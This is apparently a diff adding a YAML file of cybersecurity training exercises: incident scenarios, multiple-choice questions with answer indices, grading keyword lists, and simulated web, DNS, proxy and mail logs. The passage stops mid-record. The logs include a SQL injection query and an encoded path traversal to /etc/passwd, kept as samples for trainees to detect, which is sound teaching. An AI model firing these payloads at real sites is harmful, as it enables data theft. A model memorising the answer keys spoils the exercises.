@@ -1,0 +1,3773 @@
+# source-sha256: 3603bf9990b6565c37aaded1432d521511e74c21c37fa8e270f997c115cde63c
+# ◆ Ejercicios mixtos — contenido de la tarjeta 11 del overlay de la
+# Academia (spec 2026-11-28 §3.1). Un archivo por sección, como
+# blocks/drills/simulations.
+#
+# Anti-fuga (§4.3): hosts, IPs, cuentas y dominios inventados (.test,
+# rangos de documentación) — sin datos de scenarios/, sin ids de
+# escenario ni identificadores de alertas. Las respuestas (answer,
+# suspicious, teach,
+# ref, goal_check, fs) jamás viajan en el catálogo público.
+#
+# `ref` es el id de la ficha de academy.yaml que el ejercicio ejercita
+# (interno, sólo para los tests de mezcla §4.1): el alumno jamás ve el
+# nombre del ataque antes de responder.
+mixed_exercises:
+  title: Mixed exercises
+  scenarios:
+  - id: mx-s1
+    title: 'The "CEO" rushes a wire transfer on a Friday '
+    ref: phishing
+    context: 'It is 18:40 on a Friday and the accounting department receives an email from the "CEO" requesting
+      to wire the biweekly payroll to a new vendor with a newly opened account before the bank closes.
+      The sender clarifies that there is no time for committees: "we''ll review it on Monday". '
+    junior:
+      question: 'What is happening and what is the correct response? '
+      options:
+      - 'A legitimate vendor transaction approved by management '
+      - 'Ransomware that encrypted the CEO''s mailbox and is demanding a payment '
+      - 'A fraud that rushes the decision and changes the payment details '
+      - 'A bank error that duplicated the transfer order '
+      answer: 2
+    advanced:
+      question: 'Explain in your own words what they are trying to achieve and why the email seems believable. '
+      answer:
+      - - urgen
+        - presion
+        - prisa
+        - apremi
+        - contra reloj
+        - urgent
+        - 'pressure '
+        - 'hurry '
+        - 'rush '
+        - 'against the clock '
+        - pressur
+        - hurry
+        - hurried
+        - rush
+        - against the clock
+        - time limit
+        - deadline
+      - - suplant
+        - impersona
+        - se hace pasar
+        - fraude
+        - estafa
+        - falsific
+        - autoridad
+        - jerarqu
+        - gerencia
+        - 'spoof '
+        - 'impersonate '
+        - 'posing as '
+        - 'fraud '
+        - 'scam '
+        - 'fake '
+        - 'authority '
+        - 'hierarchy '
+        - 'management '
+        - spoof
+        - impersonat
+        - posing as
+        - pretend
+        - fraud
+        - scam
+        - fake
+        - authority
+        - hierarch
+        - management
+        - boss
+        - executive
+    teach: 'You looked at the context: an off-hours request, rushed, and bypassing the intermediate step.
+      Artificial urgency is the core technique—it takes the employee out of the normal approval workflow.
+      The new account and the "we''ll review it on Monday" are the indicators: no real payment is closed
+      without validating the vendor. Given this: verify through an out-of-band channel (known phone number),
+      never by replying to the email. '
+  - id: mx-s2
+    title: 'A configuration file that nobody published '
+    ref: lfi
+    context: 'The web team receives a complaint: when opening a link from the internal forum, a logged-in
+      visitor saw the contents of a server configuration file that was never published. The URL does not
+      exist in the site menu, and the server returned a 200 status code with the file inside. '
+    junior:
+      question: 'What is going on here? '
+      options:
+      - 'The site is serving server files outside the scope of the URL '
+      - 'A user with read permissions opened their own folder '
+      - 'The forum had a caching failure that mixed content from two different areas '
+      - 'A public backup was left exposed due to a key rotation '
+      answer: 0
+    advanced:
+      question: 'What vulnerability are they exploiting and what gives it away? '
+      answer:
+      - - traversal
+        - lfi
+        - local file
+        - inclusion
+        - recorrido
+        - valid
+        - sanitiz
+        - 'traversal '
+        - 'lfi '
+        - 'local file '
+        - 'inclusion '
+        - 'valid '
+        - 'sanitiz '
+        - sanitis
+        - unfiltered
+        - filtering
+        - input check
+      - - ruta
+        - directorio
+        - parametro
+        - path
+        - carpeta
+        - sube de nivel
+        - nivel superior
+        - 'path '
+        - 'directory '
+        - 'parameter '
+        - 'folder '
+        - 'moves up a level '
+        - 'upper level '
+        - director
+        - param
+        - folder
+        - filename
+        - file name
+        - dot dot
+        - up a level
+        - level up
+        - upper level
+        - parent
+    teach: 'The key symptom: a URL nobody requested returns a file nobody published. The site trusts what
+      the user types in the request and ends up opening paths it should have kept closed. It is always
+      a good idea to check which side of the validation the request falls on: if the server builds the
+      path using client data, any "../" or weird name will lead it where it shouldn''t go. '
+  - id: mx-s3
+    title: 'Raw errors when searching with quotes '
+    ref: sqli
+    context: 'On the sales portal, when searching for a product using quotes or weird characters, the
+      page returns raw errors and, in two cases, other customers'' shopping carts. The development team
+      hasn''t touched the code this week. '
+    junior:
+      question: 'What is the most likely explanation? '
+      options:
+      - 'A caching issue that mixes sessions of different buyers '
+      - 'The browser saved old cookies from another account and is reusing them '
+      - 'A load balancer failure that misroutes user tabs '
+      - 'Someone is manipulating the database query to read other people''s data '
+      answer: 3
+    advanced:
+      question: 'What vulnerability are they exploiting and what observation confirms it to you? '
+      answer:
+      - - inyecci
+        - sql
+        - sqli
+        - injection
+        - consulta
+        - 'inject '
+        - 'sql '
+        - 'sqli '
+        - 'injection '
+        - query
+        - inject
+        - queries
+      - - base de datos
+        - sintaxis
+        - sentencia
+        - instruccion
+        - mensaje de error
+        - query
+        - database
+        - syntax
+        - statement
+        - instruction
+        - error message
+        - data base
+        - db
+        - raw error
+        - database error
+        - sql error
+    teach: |
+      The telltale sign: the symbols you type into the form come back in the error. That means the text is being assembled directly into the query, and what should be just a value becomes part of the instruction. In day-to-day operations, the signal is always the same — a database error exposed to the user and data that doesn't belong to you appearing in your session.
+  - id: mx-s4
+    title: Someone else's session two minutes after login
+    ref: aitm
+    context: |
+      Marta logs into the corporate portal with her password and her security app code. Two minutes later, there is an active session from another country. She swears she didn't share the code and isn't traveling.
+    junior:
+      question: What is the most likely explanation?
+      options:
+      - Marta gave her authenticator app code to a fake IT support person
+      - A reverse proxy captured the session and is reusing it
+      - Her computer's clock is out of sync, duplicating the session
+      - The code generator app produces duplicate codes due to a manufacturing defect
+      answer: 1
+    advanced:
+      question: How did they steal the session if she did everything right?
+      answer:
+      - - token
+        - cookie
+        - secuestro
+        - hijack
+        - session theft
+      - - proxy
+        - reverse
+        - aitm
+        - intermediario
+        - en el medio
+        - pagina falsa
+        - sitio falso
+        - clon
+        - imita
+        - phishing
+        - man-in-the-middle
+        - in the middle
+        - fake page
+        - fake site
+        - clone
+        - mimic
+        - man in the middle
+        - mitm
+        - middleman
+        - fake website
+        - fake login
+        - fake portal
+        - imitat
+        - spoof
+        - lookalike
+    teach: |
+      She did everything right: correct password and code. The trick doesn't attack the credential; it positions itself in the middle of the login: the employee sees an identical page, submits both factors, and the attacker uses them in real-time against the real site. That's why a second factor via app doesn't save you: the theft is of the already authenticated session, not the code. The sign in the logs: a new session from a foreign country immediately after a legitimate login.
+  - id: mx-s5
+    title: 900 login attempts in three minutes
+    ref: bruteforce
+    context: |
+      In three minutes, 900 login attempts arrive against the same customer portal user from dozens of different sources. The real user is in a meeting and is not trying to log in.
+    junior:
+      question: What is happening?
+      options:
+      - Brute-force attack trying passwords against a single account
+      - The user forgot their password and their browser is retrying automatically
+      - A monitoring script verifying credentials every minute
+      - A portal update revalidating all sessions
+      answer: 0
+    advanced:
+      question: What pattern defines the attack and why isn't it a system glitch?
+      answer:
+      - - fuerza bruta
+        - brute
+        - diccionario
+        - adivin
+        - botnet
+        - distribuido
+        - brute force
+        - dictionary
+        - guess
+        - distributed
+      - - automat
+        - bots
+        - script
+        - rafaga
+        - humano
+        - dispers
+        - herramienta
+        - coordinad
+        - masiv
+        - burst
+        - human
+        - tool
+        - coordinat
+        - mass
+        - many sources
+        - speed
+    teach: |
+      Volume and dispersion tell the whole story: 900 attempts in three minutes from dozens of sources against ONE account. A system glitch doesn't target a single account or fire off in a burst. It's the classic dictionary pattern — and in the SOC, the first thing done is implementing a rate limit per source and locking the target account while reviewing whether the attacker succeeded on any line.
+  - id: mx-s6
+    title: Fourteen approval prompts nobody asked for
+    ref: mfa-fatigue
+    context: |
+      Paula receives 14 approval notifications on her phone in five minutes without having initiated a login. Tired of it, she accepts the last one. Shortly after, someone accesses her corporate email from another city.
+    junior:
+      question: What technique did they use to get in?
+      options:
+      - Her phone synced incorrectly and duplicated the notifications
+      - The code app sent alerts to multiple employees due to a bug
+      - She approved her own login and the system logged it twice
+      - They kept sending prompts until she approved one she didn't request
+      answer: 3
+    advanced:
+      question: Why didn't the second factor stop the access?
+      answer:
+      - - fatiga
+        - bombardeo
+        - push
+        - insistencia
+        - spam
+        - satur
+        - hartazgo
+        - agota
+        - fatigue
+        - bombardment
+        - persistence
+        - saturation
+        - exhaust
+        - bombard
+        - flood
+        - persist
+        - tired
+        - annoy
+        - prompt bomb
+      - - contrasena
+        - credencial
+        - ingenieria social
+        - humano
+        - victima
+        - engan
+        - cede
+        - password
+        - credential
+        - social engineering
+        - human
+        - victim
+        - tr
+        - gives in
+        - trick
+        - deceiv
+        - decept
+        - give in
+        - gave in
+        - approv
+    teach: |
+      The attack doesn't break anything: it uses patience. While the attacker keeps the login open with the password, the employee receives bursts of prompts; at the umpteenth one, they approve just to make them stop. The second factor is still working "fine" — the victim approved it. The countermeasure is both cultural and technical: upon an unrequested prompt, change the password and report it, and on the system side, limit push retries within a short window.
+  - id: mx-s7
+    title: Passwords on a forum and someone logged in
+    ref: cred-dump
+    context: |
+      A list with company emails and passwords appears on a public forum. We verify: the user mlopez was using exactly that password on the customer portal and two days ago someone logged into that account from another country.
+    junior:
+      question: What actually happened?
+      options:
+      - A keylogger installed on mlopez's workstation that copied the password
+      - Credentials leaked on another site and reused against the portal
+      - An attack on the mail server that altered the passwords
+      - A database error that exposed the encrypted passwords
+      answer: 1
+    advanced:
+      question: What is the complete chain of the incident?
+      answer:
+      - - filtr
+        - leak
+        - brecha
+        - breach
+        - dump
+        - expuest
+        - filter
+        - expos
+        - published
+        - public forum
+      - - reutiliz
+        - reuso
+        - stuffing
+        - relleno de credenciales
+        - misma clave
+        - misma contrasena
+        - otro servicio
+        - otro sitio
+        - reus
+        - credential stuffing
+        - same password
+        - other service
+        - other site
+        - re-us
+        - recycl
+        - another service
+        - another site
+    teach: |
+      You looked at two pieces: the list on the forum and the access with those same credentials. Nothing was hacked here — the password was leaked on another service and the attacker tested it against us. That's why reuse matters more than length: that's why multi-factor is enforced on all systems that support it and stolen credential lists (dumps) are checked against our accounts.
+  - id: mx-s8
+    title: Locked files and deleted backups
+    ref: ransomware
+    context: |
+      On a Monday morning, the sales workstations boot up and all work files end with the ".bloqueado" extension, with a ransom note (.txt) on the desktop. The overnight backup was also unusable: nobody corrupted it by hand; its snapshots (the recovery points Windows saves on its own) were deleted.
+    junior:
+      question: 'What is going on here? '
+      options:
+      - Massive encryption that also deleted the backups
+      - A system update that renamed the files
+      - A disk error that corrupted the week's files
+      - A file server issue that lost permissions
+      answer: 0
+    advanced:
+      question: What are they trying to achieve and what two movements confirm it?
+      answer:
+      - - ransomware
+        - cifra
+        - cifrad
+        - extorsi
+        - secuestro
+        - encrypt
+        - extort
+        - hijack
+        - ransom
+        - blackmail
+      - - copia
+        - backup
+        - sombra
+        - vss
+        - elimin
+        - destru
+        - irrecuper
+        - imposibilit
+        - restaur
+        - copy
+        - shadow
+        - delet
+        - destr
+        - unrecoverable
+        - prevent
+        - restor
+        - back up
+        - copies
+        - snapshot
+        - wipe
+        - recover
+        - roll back
+    teach: |
+      You looked at the double pattern: mass-renominated files AND destroyed copies. Encryption is only good for business if you cannot roll back, which is why the second move is deleting shadow copies and backups before demanding payment. In response to this: isolate the workstation, do not pay, and restore from a pre-incident, verified backup.
+  - id: mx-s9
+    title: Random subdomains at all hours
+    ref: dns-tunnel
+    context: |
+      From a marketing workstation, hundreds of queries per second go out to subdomains with purely random names (letters and numbers) of an external domain. Each query travels with very few bytes, but the rate is constant throughout the day, even when the person is not working.
+    junior:
+      question: 'What is the most likely explanation? '
+      options:
+      - The internet provider retrying failed queries
+      - A scanner reviewing the company's known domains
+      - Someone uses DNS to carry data back and forth with an external server
+      - A browser querying many sites at once in the background
+      answer: 2
+    advanced:
+      question: What weakness do they exploit and what observation gives it away?
+      answer:
+      - - dns
+        - tunel
+        - tunnel
+        - exfiltr
+        - canal encubierto
+        - c2
+        - covert channel
+        - command and control
+        - data theft
+      - - automat
+        - generad
+        - maquina
+        - algoritm
+        - dga
+        - sin intervencion
+        - no lo escribe
+        - generat
+        - machine
+        - algorithm
+        - without intervention
+        - doesn't type
+        - no human
+        - no person
+        - no user
+        - nobody types
+        - does not type
+    teach: |
+      You looked at two things: no person types the names (they are generated) and no user produces the rhythm (it's a machine talking to itself). DNS is rarely filtered, so the attacker uses it as a pipe. The signal is not a weird query but the pattern: random subdomain + constant frequency + round-trip bytes.
+  - id: mx-s10
+    title: Other departments' employee files after hours
+    ref: insider
+    context: |
+      An HR person accesses folders of employee files from other departments outside their usual hours, between 22:00 and 23:30, several days in a row. The system shows that their voluntary resignation becomes effective this Friday.
+    junior:
+      question: 'What is going on here? '
+      options:
+      - A permissions error inherited by the employee file folder
+      - An access that may be legitimate but breaks their usual pattern
+      - An external attack that stole the HR user's session
+      - The nightly backup routine that copies those folders daily
+      answer: 1
+    advanced:
+      question: What three facts together make you suspicious and whose risk is it?
+      answer:
+      - - anomal
+        - inusual
+        - nocturn
+        - noche
+        - patron
+        - madrugada
+        - unusual
+        - night
+        - pattern
+        - early morning
+        - abnormal
+        - late
+        - after hours
+        - after-hours
+        - off hours
+        - off-hours
+        - odd hour
+        - outside
+      - - insider
+        - amenaza interna
+        - interno
+        - renunci
+        - se va
+        - saliente
+        - fuga
+        - exfiltr
+        - robo de informacion
+        - se lleva
+        - insider threat
+        - internal
+        - resign
+        - leaving
+        - departing
+        - leak
+        - data theft
+        - taking
+        - inside threat
+        - quit
+        - departure
+        - steal
+    teach: |
+      You looked at the intersection of three signals: access to things outside their area, at hours they don't normally work, and an upcoming departure date. None alone is enough — the permission existed and working late is not a crime — but together they describe opportunity and intent. The material told you that internal risk is measured against the user's own pattern, not against a list of prohibitions.
+  - id: mx-s11
+    title: The installer doesn't match the published hash
+    ref: supply-chain
+    context: |
+      After a routine update of the billing tool (known vendor, downloaded from the official site), the program started sending packets to a destination that doesn't appear in any documentation. The hash of the installer published on the vendor's site does not match the one executed on the machine.
+    junior:
+      question: 'What is the most likely explanation? '
+      options:
+      - A browser virus infected the installer after downloading it
+      - The tool uses a new server that the vendor didn't document
+      - The official site published a wrong hash due to an error
+      - The update package was altered before installing
+      answer: 3
+    advanced:
+      question: Why is it serious and what gives away the tampering?
+      answer:
+      - - cadena de suministro
+        - supply chain
+        - suministro
+        - proveedor
+        - tercero
+        - comprometid
+        - troyaniz
+        - intervenid
+        - manipulad
+        - alterad
+        - adulterad
+        - supply
+        - vendor
+        - third party
+        - compromis
+        - trojan
+        - interven
+        - manipulat
+        - alter
+        - adulterat
+        - supplier
+        - provider
+        - third-party
+        - tamper
+        - modif
+      - - backdoor
+        - puerta trasera
+        - malicios
+        - malware
+        - troyan
+        - confia
+        - legitim
+        - confianza
+        - control remoto
+        - c2
+        - malici
+        - trojan
+        - trust
+        - remote control
+        - legit
+        - back door
+    teach: |
+      You looked at the chain of trust: the file arrived through the official channel, yet it ended up different from what was published. That hash mismatch is material proof that someone touched it along the way — the vendor didn't do it on purpose, their distribution was tampered with. The lesson: trust is verified with hashes and signatures, not with the vendor's name.
+  - id: mx-s12
+    title: A standard account with administrator privileges
+    ref: priv-esc
+    context: |
+      On a workstation, a standard account that only uses the browser is seen running processes with administrator permissions. When checking the account's security level, the system shows the debug privilege as active (the one that allows reading the memory of other processes), which that account shouldn't have at all.
+    junior:
+      question: 'What is going on here? '
+      options:
+      - A security viewer bug showing old data
+      - Something elevated the permissions of a standard account without authorization
+      - The account was created as an administrator from the beginning
+      - The browser asks for elevated permissions to function properly
+      answer: 1
+    advanced:
+      question: What weakness do they exploit and how is control consolidated?
+      answer:
+      - - escalad
+        - escalacion
+        - eleva
+        - elevac
+        - escalation
+        - sube de nivel
+        - suben de nivel
+        - privesc
+        - uac
+        - 'moves up a level '
+        - escalat
+        - elevat
+        - level up
+        - moves up a level
+      - - token
+        - debug
+        - lsass
+        - inyec
+        - persist
+        - instal
+        - credencial
+        - dump
+        - volcad
+        - credential
+        - inject
+        - install
+    teach: |
+      You looked at the distance between the role and the privilege: a standard user account with debug privilege enabled is an already accomplished escalation, not a weird configuration. The material told you that the attacker doesn't need to break anything if they can escalate: they consolidate control by elevating permissions, and from up there they read, install, and persist.
+  - id: mx-s13
+    title: A document asking to enable content
+    ref: dropper
+    context: |
+      Upon opening a purchase document, the file asks to "enable content" and, immediately after, a process appears that downloads an executable from a short URL and runs it. The document was attached to an email from a supposed vendor using the order as an excuse.
+    junior:
+      question: 'What is going on here? '
+      options:
+      - A document that downloads and executes code when content is enabled
+      - A legitimate macro from the purchasing template that got updated
+      - An automatic editor update downloading a component
+      - The antivirus isolating the file while analyzing it in the cloud
+      answer: 0
+    advanced:
+      question: What two steps does the attack chain and what is the prior deception?
+      answer:
+      - - macro
+        - vba
+        - script
+        - codigo embebido
+        - embedded code
+      - - descarg
+        - payload
+        - segunda etapa
+        - malware
+        - dropper
+        - downloader
+        - download
+        - second stage
+        - second-stage
+      - - phishing
+        - ingenieria social
+        - pretexto
+        - suplant
+        - falso proveedor
+        - impersona
+        - se hace pasar
+        - social engineering
+        - 'spoof '
+        - 'impersonate '
+        - 'posing as '
+        - spoof
+        - impersonat
+        - posing as
+        - pretend
+        - pretext
+        - fake vendor
+        - fake supplier
+        - fake provider
+    teach: |
+      You looked at the complete staircase: the email gives the context (the order), the document asks to enable content, and right after that the download starts. Each step is voluntary by the user, which is why the deception works. The material told you that the macro isn't the problem — it's the door: what matters is what it downloads and executes next.
+  - id: mx-s14
+    title: CPU at 100% in the middle of the night, with no known task
+    ref: cryptominer
+    context: |
+      A design workstation that was always quiet now has the processor at 100% in the middle of the night and maintains outbound connections to an unusual port of an external service. When you kill the process from the task manager, minutes later it reappears on its own.
+    junior:
+      question: 'What is the most likely explanation? '
+      options:
+      - The nightly backup compressing the design files
+      - A very long render by the design team saturating the processor
+      - A cryptocurrency miner using the machine without permission
+      - A system update running in the background
+      answer: 2
+    advanced:
+      question: What gives away the unauthorized use of the machine?
+      answer:
+      - - minero
+        - mineria
+        - minado
+        - cripto
+        - cryptominer
+        - cryptojack
+        - xmrig
+        - pool
+        - miner
+        - mining
+        - crypto
+      - - persist
+        - reaparec
+        - reinici
+        - resucit
+        - se reinstala
+        - autoinici
+        - se relanza
+        - reappear
+        - comes back
+        - come back
+        - came back
+        - restart
+        - relaunch
+        - respawn
+        - resurrect
+        - reinstall
+        - autostart
+        - auto-start
+    teach: |
+      You looked at three signs together: maxed-out resources with no known task, an unusual external port, and a process that comes back to life. The material told you that the miner does not hide its CPU hunger or its conversation with the pool — what it does try to do is return after every shutdown. The signal is the cycle, not the isolated spike.
+  - id: mx-s15
+    title: The pulse every 60 seconds, day and night
+    ref: c2
+    context: |
+      From a workstation, connections go out to the same external domain every 60 seconds, day and night, with packet sizes almost identical. The domain was registered three weeks ago and is not on any internal list of known services.
+    junior:
+      question: 'What is going on here? '
+      options:
+      - A browser with a mail tab refreshing by itself
+      - Internal monitoring querying a downed service every minute
+      - Periodic and regular communication with an attacker server
+      - A time service synchronizing the clock with an external server
+      answer: 2
+    advanced:
+      question: What two characteristics of the traffic give it away?
+      answer:
+      - - periodic
+        - regular
+        - constante
+        - intervalo
+        - metronom
+        - ritmo fijo
+        - beacon
+        - interval
+        - constant
+        - consistent
+        - fixed rhythm
+        - every 60
+        - heartbeat
+      - - reciente
+        - nuevo
+        - joven
+        - fresco
+        - desconocido
+        - reputacion
+        - recent
+        - new
+        - young
+        - fresh
+        - unknown
+        - reputation
+        - weeks
+    teach: |
+      You looked at the pulse: every 60 seconds, same size, regardless of what the person does. Nothing legitimate has such a regular clock — it's the heartbeat of a small program asking if there are orders. The material told you that beaconing is hunted by temporal regularity and fresh domain, not by the content of the packets.
+  records:
+  - id: mx-r1
+    title: A block of DNS queries in the morning
+    ref: c2
+    log:
+    - '2026-11-19 09:02:11 dns01: query A api-pagos-empresas.test -> 10.66.8.30 (NOERROR)'
+    - '2026-11-19 09:02:39 dns01: query A descargas-internas.test -> 10.66.8.31 (NOERROR)'
+    - '2026-11-19 09:03:07 dns01: query A correo-electronico.test -> 10.66.8.12 (NOERROR)'
+    - '2026-11-19 09:03:22 dns01: query A q7m2x9f4k2la.sync-docs-88.test (NXDOMAIN)'
+    - '2026-11-19 09:03:51 dns01: query A api-pagos-empresas.test -> 10.66.8.30 (NOERROR)'
+    - '2026-11-19 09:04:03 dns01: query A oficinasur.telefonos-empresa.test (NXDOMAIN)'
+    - '2026-11-19 09:04:30 dns01: query A descargas-internas.test -> 10.66.8.31 (NOERROR)'
+    - '2026-11-19 09:04:58 dns01: query A correo-electronico.test -> 10.66.8.12 (NOERROR)'
+    - '2026-11-19 09:05:12 dns01: query A cdn-ventas.test -> 10.66.8.44 (NOERROR)'
+    - '2026-11-19 09:05:44 dns01: query A api-pagos-empresas.test -> 10.66.8.30 (NOERROR)'
+    - '2026-11-19 09:06:09 dns01: query A q7m2x9f4k2la.sync-docs-88.test (NXDOMAIN)'
+    suspicious:
+    - 3
+    junior:
+      question: Looking at the DNS queries, which one is malicious and why?
+      options:
+      - 'The 09:05:12 one: the CDN domain resolves within the network'
+      - 'The 09:03:22 one: random name that does not correspond to any known service'
+      - 'The 09:04:03 one: the NXDOMAIN response indicates the domain is malicious'
+      - 'The 09:02:11 one: the payment service is queried more times than the others'
+      answer: 1
+    teach: |
+      The signal is the shape of the name, not the error: "q7m2x9f4k2la" is generated noise, and the fact that it appears again seconds later indicates a program calling its server. Loose NXDOMAINs from legitimate domains (typos, decommissioned services) are everyday noise — the repeated random name pattern is what gives away the attacker's communication.
+  - id: mx-r2
+    title: Proxy traffic for two days
+    ref: exfil
+    log:
+    - '2026-11-20 09:14:02 proxy01: ALLOW GET cdn-ventas.test/main.css 200 48KB from 10.66.8.47'
+    - '2026-11-20 09:31:55 proxy01: ALLOW GET correo-electronico.test/mail 200 122KB from 10.66.8.47'
+    - '2026-11-20 11:02:40 proxy01: ALLOW GET api-pagos-empresas.test/facturas 200 87KB from 10.66.8.47'
+    - '2026-11-20 14:47:19 proxy01: ALLOW GET descargas-internas.test/manual.pdf 200 1.2MB from 10.66.8.47'
+    - '2026-11-20 17:05:33 proxy01: ALLOW GET cdn-ventas.test/banner.png 200 310KB from 10.66.8.47'
+    - '2026-11-20 23:41:08 proxy01: ALLOW POST archivos-empresa.test/upload 201 41943040B from 10.66.8.47'
+    - '2026-11-21 08:12:44 proxy01: ALLOW GET correo-electronico.test/mail 200 96KB from 10.66.8.47'
+    - '2026-11-21 09:20:16 proxy01: ALLOW GET api-pagos-empresas.test/facturas 200 74KB from 10.66.8.47'
+    - '2026-11-21 10:58:02 proxy01: ALLOW GET cdn-ventas.test/main.js 200 220KB from 10.66.8.47'
+    - '2026-11-21 12:33:51 proxy01: ALLOW GET descargas-internas.test/lista.xlsx 200 64KB from 10.66.8.47'
+    suspicious:
+    - 5
+    junior:
+      question: What traffic in the block needs to be investigated?
+      options:
+      - 'The 12:33 one: an Excel spreadsheet is downloaded from an internal service'
+      - 'The 14:47 one: a 1.2 MB manual is downloaded, a fairly large file'
+      - 'The 09:14 one: the first request of the day goes to a CDN and not to the intranet'
+      - 'The 23:41 one: a 40 MB upload to an external service off-hours'
+      answer: 3
+    teach: |
+      You read the correct column: downloads all day, and suddenly a 40 MB upload at 23:41. The outgoing volume (not incoming) and the off-hours timing relative to the user's pattern are classic exfiltration. A 1.2 MB manual at 14:47 during work hours is the noise you have to get used to — anomaly is always measured against the user's pattern, not against a single threshold.
+  - id: mx-r3
+    title: Emails from a morning in the gateway
+    ref: phishing
+    log:
+    - '2026-11-21 08:14:02 gw-mail: from=noticias@boletin-semanal.test to=rrhh@comercio-sur.test subject="Reunión
+      semanal" result=clean'
+    - '2026-11-21 08:31:40 gw-mail: from=noreply@cdn-ventas.test to=ventas@comercio-sur.test subject="Reporte
+      diario" result=clean'
+    - '2026-11-21 09:02:11 gw-mail: from=soporte@descargas-internas.test to=mesa@comercio-sur.test subject="Ticket
+      4471" result=clean'
+    - '2026-11-21 09:17:55 gw-mail: from=facturas@logistica-sur-2026.test to=compras@comercio-sur.test
+      subject="Factura 88214 - revise hoy" result=clean attach= factura-88214.html'
+    - '2026-11-21 10:04:23 gw-mail: from=rrhh@comercio-sur.test to=todos@comercio-sur.test subject="Cursos
+      del trimestre" result=clean'
+    - '2026-11-21 11:38:17 gw-mail: from=envios@archivos-empresa.test to=deposito@comercio-sur.test subject="Aviso
+      de despacho" result=clean'
+    - '2026-11-21 12:45:09 gw-mail: from=boletin@boletin-semanal.test to=rrhh@comercio-sur.test subject="Newsletter"
+      result=clean'
+    - '2026-11-21 14:22:36 gw-mail: from=ayuda@comercio-sur.test to=usuarios@comercio-sur.test subject="Mantenimiento"
+      result=clean'
+    - '2026-11-21 15:50:44 gw-mail: from=noreply@api-pagos-empresas.test to=contabilidad@comercio-sur.test
+      subject="Comprobante" result=clean'
+    suspicious:
+    - 3
+    junior:
+      question: Which of these emails belongs on the review list?
+      options:
+      - 'The one at 09:17: a sender imitating billing with a .html attachment'
+      - 'The one at 14:22: an internal email sent to the general user list'
+      - 'The one at 08:14: a weekly newsletter from an external domain to HR'
+      - 'The one at 11:38: a shipping notice arriving at the warehouse area'
+      answer: 0
+    teach: |
+      The gateway says "clean" on all of them: the filter isn't the clue. The three pieces in a single line are the classic combo — a domain imitating a trusted sender, a .html attachment (which opens a fake page), and a subject with an expiration date. None of the other lines put those pieces together. That's why email triage looks at the combination of indicators, not the filter's verdict.
+  - id: mx-r4
+    title: Access log from a morning of shopping
+    ref: sqli
+    log:
+    - '2026-11-22 10:01:14 web01: GET / 200 18221 10.66.8.51 "Mozilla/5.0"'
+    - '2026-11-22 10:01:39 web01: GET /productos/zapatos 200 9442 10.66.8.51 "Mozilla/5.0"'
+    - '2026-11-22 10:02:07 web01: GET /buscar?q=zanahoria 200 5108 10.66.8.51 "Mozilla/5.0"'
+    - '2026-11-22 10:02:41 web01: GET /css/main.css 200 41277 10.66.8.51 "Mozilla/5.0"'
+    - '2026-11-22 10:03:12 web01: GET /buscar?q=1''%20UNION%20SELECT%20usuario,clave%20FROM%20clientes--
+      200 4821 203.0.113.9 "curl/8.5.0"'
+    - '2026-11-22 10:03:29 web01: GET /productos/campera 200 8871 10.66.8.51 "Mozilla/5.0"'
+    - '2026-11-22 10:04:02 web01: GET /js/app.js 200 96004 10.66.8.51 "Mozilla/5.0"'
+    - '2026-11-22 10:04:47 web01: GET /buscar?q=mesada 200 4980 10.66.8.51 "Mozilla/5.0"'
+    - '2026-11-22 10:05:16 web01: GET /carrito 200 7312 10.66.8.51 "Mozilla/5.0"'
+    - '2026-11-22 10:05:58 web01: GET /favicon.ico 200 1540 10.66.8.51 "Mozilla/5.0"'
+    suspicious:
+    - 4
+    junior:
+      question: Which line of the access log needs to be investigated?
+      options:
+      - 'The one at 10:05:58: it requests the favicon at the end of the navigation'
+      - 'The one at 10:02:07: a plaintext search in the q parameter'
+      - 'The one at 10:03:12: the q parameter carries database statements'
+      - 'The one at 10:04:47: a second search for a different product'
+      answer: 2
+    teach: |
+      The bad line doesn't hide itself: the search query contains words that belong to internal database queries — "UNION SELECT", table names, comments. What should just be search text turned into an instruction. The "200" in the response says the server replied, not that the exploitation succeeded: a 200 can also be an error page. To confirm this, you need to look at the response size and content. The pattern to repeat in the filter is simple — SQL symbols in GET parameters always go to review.
+  - id: mx-r5
+    title: Site download requests
+    ref: lfi
+    log:
+    - '2026-11-22 11:20:03 web02: GET /index.php 200 12044 10.66.8.52 "Mozilla/5.0"'
+    - '2026-11-22 11:20:29 web02: GET /archivos/lista.pdf 200 204816 10.66.8.52 "Mozilla/5.0"'
+    - '2026-11-22 11:21:07 web02: GET /estilos/tema.css 200 8812 10.66.8.52 "Mozilla/5.0"'
+    - '2026-11-22 11:21:44 web02: GET /descargar?archivo=..%2f..%2f..%2fetc%2fpasswd 200 2314 203.0.113.9
+      "curl/8.5.0"'
+    - '2026-11-22 11:22:10 web02: GET /archivos/informe.pdf 200 88320 10.66.8.52 "Mozilla/5.0"'
+    - '2026-11-22 11:22:38 web02: GET /img/logo.png 200 6612 10.66.8.52 "Mozilla/5.0"'
+    - '2026-11-22 11:23:15 web02: GET /descargar?archivo=guia.pdf 200 44901 10.66.8.52 "Mozilla/5.0"'
+    - '2026-11-22 11:23:52 web02: GET /js/panel.js 200 51233 10.66.8.52 "Mozilla/5.0"'
+    - '2026-11-22 11:24:29 web02: GET /archivos/plantilla.docx 200 127744 10.66.8.52 "Mozilla/5.0"'
+    suspicious:
+    - 3
+    junior:
+      question: Which line breaks what the site should allow?
+      options:
+      - 'The one at 11:24: requests a .docx from the site''s file folder'
+      - 'The one at 11:20: serves a PDF from /archivos to an internal client'
+      - 'The one at 11:21: requests a system file with encoded ".." in the URL'
+      - 'The one at 11:23: passes the file name through the "archivo" parameter'
+      answer: 2
+    teach: |
+      The "archivo" parameter contains repeated "..%2f": ".." means "go up a directory" and %2f is the encoded slash "/". It gets encoded to bypass filters that only look for "../" in plaintext; the server decodes it and interprets "go up directories". The destination, moreover, is not a site document: it's a system configuration file. That combination (leaving the requested directory + a file no one was supposed to see) is exactly what makes a download out of bounds. Normal downloads from the same URL with real names show what legitimate traffic looks like.
+  - id: mx-r6
+    title: Traffic from a site with a contact form
+    ref: webshell
+    log:
+    - '2026-11-23 14:02:11 web03: GET /archivos/2026/informe.pdf 200 88320 10.66.8.53 "Mozilla/5.0"'
+    - '2026-11-23 14:05:47 web03: GET /archivos/2026/logo.png 200 6612 10.66.8.53 "Mozilla/5.0"'
+    - '2026-11-23 14:11:03 web03: POST /contacto.php 200 1544 10.66.8.53 "Mozilla/5.0"'
+    - '2026-11-23 14:19:36 web03: GET /archivos/2026/plantilla.docx 200 127744 10.66.8.53 "Mozilla/5.0"'
